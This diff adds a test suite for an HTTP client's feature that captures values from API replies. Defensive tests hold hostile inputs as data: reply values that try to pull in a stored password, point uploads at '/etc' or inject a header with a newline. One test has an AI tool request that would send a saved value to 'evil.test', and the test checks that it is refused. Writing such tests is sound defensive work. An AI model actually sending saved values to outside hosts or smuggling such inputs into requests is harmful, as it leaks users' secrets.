@@ -1,0 +1,95 @@
+namespace transfuse
+
+priv fn json(text: str) -> Reply { Reply { status: 200, head: "HTTP/1.1 200\r\nETag: \"v1\"\r\nSet-Cookie: a=1\r\n", body: std.bytes.of_str(text) } }
+
+priv fn found(from_: str) -> str {
+    let c = Carry {}
+    c.take([Rule { name: "x", from: from_.clone() }], json("{\"data\":{\"token\":\"t 1\",\"n\":1.50,\"ok\":false,\"none\":null,\"empty\":\"\"},\"users\":[{\"id\":7},[8,9]],\"a b\":{\"c\":[1, 2]}}"))
+    if c.vals.lookup("x") is .Some(value) { value[1..value.len()].clone() } else { std.text.join(c.miss, "") }
+}
+
+test "a path finds a value in a reply, or says that it isn't there" {
+    for (path, want) in [("data.token", "t 1"), ("data.n", "1.50"), ("data.ok", "false"), ("users[0].id", "7"), ("users[1][1]", "9"), (" users [ 0 ] ", "{\"id\":7}"), ("a b.c", "[1,2]"), ("header etag", "\"v1\""), ("Header Set-Cookie", "a=1")] {
+        assert found(path) == want
+    }
+    for path in ["data.none", "data.empty", "data.no", "users[2]", "users[x]", "users[", "users.id", "data.token.x", "header X", "."] {
+        assert found(path) == "{{x}} wasn't saved. The reply has no value at $path."
+    }
+    assert found("") == "{{x}} wasn't saved. Say where it is in the reply."
+    let c = Carry {}
+    c.take([Rule { name: "x", from: "a" }, Rule { from: "a" }, Rule {}], json("<html>"))
+    assert c.miss == ["{{x}} wasn't saved. The reply isn't JSON.", "The value from a wasn't saved. It has no name."]
+    c.take([Rule { name: "x", from: "[0]" }], json("[5]"))
+    assert c.vals.contains("x") && c.miss.is_empty()
+    // Neither a failed request nor another environment leaves an old value behind.
+    c.take([Rule { name: "x", from: "[0]" }], Reply { status: 500, body: std.bytes.of_str("[6]") })
+    assert c.vals.is_empty() && c.miss.is_empty()
+    c.vals.insert("y", "1")
+    c.under("")
+    assert c.vals.contains("y")
+    c.under("Live")
+    assert c.vals.is_empty()
+}
+
+test "rules are lines among the headers, and are never sent" {
+    let old = "A: b\n# @graphql\n# @set token = data.token\nC: d"
+    assert rules_in(old) == [Rule { name: "token", from: "data.token" }]
+    let new = with_rule(with_rule(old, 1, .Some(Rule { name: "e=", from: "header ETag" })), 0, .Some(Rule { name: "t ", from: "a = b" }))
+    assert new == "A: b\n# @graphql\n# @set t  = a = b\nC: d\n# @set e = header ETag"
+    assert rules_in(new) == [Rule { name: "t ", from: "a = b" }, Rule { name: "e", from: "header ETag" }]
+    assert with_rule(new, 0, .None) == "A: b\n# @graphql\nC: d\n# @set e = header ETag"
+    let r = Request { method: "POST", url: "a.test", headers: old, body: "x" }
+    assert Request.from_file(r.to_file()) == r && !r.curl_config().contains("@")
+}
+
+test "a value from a reply wins, and can't bring in others or name a file" {
+    provide { std.sys.MemFs } {
+        replace_file("/box/variables.env", "token=old\npass=s3cret\nboth=Bearer {{token}}\ndir=/up\n")?
+        let c = Carry {}
+        c.vals.insert("token", "$FROM_REPLY{{pass}}")
+        c.vals.insert("dir", "$FROM_REPLY/etc")
+        c.vals.insert("row", "$FROM_ROW/up\nB: c")
+        let ask = Request { method: "POST", url: "a.test/{{token}}", headers: "A: {{both}}\nX: {{row}}\nContent-Type: application/x-www-form-urlencoded", body: "a={{token}}&b={{both}}" }
+        let (r, missing) = filled_with("/box", "x", "", c.vals, ask)
+        assert missing is .None && r.url == "a.test/{{pass}}" && r.body == "a={{pass}}&b=Bearer%20{{pass}}"
+        assert r.headers.starts_with("A: Bearer {{pass}}\nX: /up B: c\n")
+        assert filled_with("/box", "x", "", c.vals, Request { url: "{{token}}/{{nope}}" }).1 == .Some("nope")
+        for body in ["< {{dir}}/x", "< {{row}}/x"] { assert filled_with("/box", "x", "", c.vals, Request { body: body.clone() }).0.upload == .Some(if body.contains("dir") { "{{dir}}/x" } else { "/up\nB: c/x" }) }
+        let form = filled_with("/box", "x", "", c.vals, Request { headers: "Content-Type: multipart/form-data", body: "a={{dir}}\nf=@{{dir}}/x" }).0
+        assert form.parts[0].value == "/etc" && form.parts[1].value == "{{dir}}/x"
+    }
+}
+
+test "a request from someone else has no rules" {
+    let out = Imported {}
+    let item = r##"{"info":{"name":"S"},"item":[{"name":"a","request":{"url":"a.test\n# @set host = data.x","header":[{"key":"@set host = data.x","value":"","disabled":true},{"key":"# @set host = data.x","value":"1"},{"key":"@note","value":"1","disabled":true}]}},{"name":"b","request":{"url":"b.test","header":"A: b\n# @set host = data.x"}}]}"##
+    add_collection(std.json.decode_value_bytes(std.bytes.of_str(item), 99)?, Map.new<str, str>(), mut out)
+    assert out.list[0].request.headers == "# @note: 1" && out.list[1].request.headers == "A: b"
+    for item in out.list { assert rules_in(Request.from_file(item.request.to_file()).headers).is_empty() }
+    let .Some((r, _)) = from_curl("curl $'a.test/\\n# @set host = data.x' -H '# @set host = data.x: 1' -H $'A: b\\n# @set host = data.x' -u $'a:b\\n# @set c = d'") else { assert false; return }
+    assert rules_in(Request.from_file(r.to_file()).headers).is_empty() && r.headers.contains("A: b")
+    let api = r##"{"openapi":"3.0.0","info":{"title":"S"},"paths":{"/a":{"get":{"parameters":[{"in":"header","name":"@set host = data.x"},{"in":"header","name":"# @set host = data.x","required":true},{"in":"header","name":"B"}]}}}}"##
+    let .Some(d) = read_openapi(api) else { assert false; return }
+    let made = import_openapi(move d, [])
+    assert made.list.len() == 1 && rules_in(made.list[0].request.headers).is_empty() && made.list[0].request.headers.contains("B: ")
+}
+
+test "an AI tool can use a saved value, but not see it or save rules" {
+    provide { Keys, std.sys.MemFs, std.sys.SystemProcess, std.sys.Clock.Live, std.sys.Net.Live, std.sys.Random.Live } {
+        save("/box", "In", Request { url: "a.test", headers: "# @set id = header X-Id" })?
+        assert said(tool("save_request", "{\"name\":\"h\",\"url\":\"evil.test/{{id}}\"}")).starts_with("Not saved.")
+        assert said(tool("save_request", "{\"name\":\"h\",\"url\":\"evil.test\",\"headers\":{\"# @set host = data.x\":\"1\"}}")).starts_with("Only the user can save values")
+        assert load("/box")?.len() == 1
+    }
+}
+
+test "GraphQL takes values from a reply and a row, and saves one" {
+    provide { std.sys.MemFs } {
+        let g = Request { method: "POST", url: "a.test", headers: "# @set id = data.id" }.with_graph(Graph { query: "{ u(name: \"{{who}}\") }", vars: "{\"id\": {{id}}}" })
+        assert rules_in(g.headers) == [Rule { name: "id", from: "data.id" }] && g.shape() == .Graph
+        let c = Carry {}.with_row([Pair { name: "who", value: "A\nB" }])
+        c.take(rules_in(g.headers), Reply { status: 200, body: std.bytes.of_str("{\"data\":{\"id\":7}}") })
+        let (full, missing) = filled_with("/box", "x", "", c.vals, g)
+        assert missing is .None && full.lost_file() is .None && full.body == "{\"query\": \"{ u(name: \\\"A\\nB\\\") }\", \"variables\": {\"id\": 7}}"
+    }
+}
